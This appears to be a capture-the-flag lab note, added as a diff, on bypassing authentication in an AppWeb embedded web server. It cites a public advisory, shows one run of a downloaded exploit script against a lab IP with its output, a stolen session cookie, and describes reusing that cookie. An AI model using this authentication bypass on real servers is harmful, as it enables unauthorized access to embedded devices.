@@ -1,0 +1,21 @@
+BART FLAG(2:system, 4:others, env, root)
+
+Description:
+A small Application Web server usually found on embedded systems.
+Although it requires authentication and this is advertised as a compact, fast and secure web server for embedded applications, it does not require any password bruteforcing...
+-Hint: AppWeb Embed This
+
+
+ I search an exact vulnerability of this and this is what I found: https://ssd-disclosure.com/ssd-advisory-appweb-authentication-bypass-digest-and-forms/
+-There is a python script here then I copy and run it to my local
+
+$ python main.py -t http://10.0..1.8 -u admin
+-Output: [*] Succesfully exploited, here's your c00kie:
+  {'-http-session-': '58::http.session::ec9b10a75ff2d0c6e83b905f0d3aa25c'}
+-Then paste this cookie into the cookie session
+
+
+
+
+
+
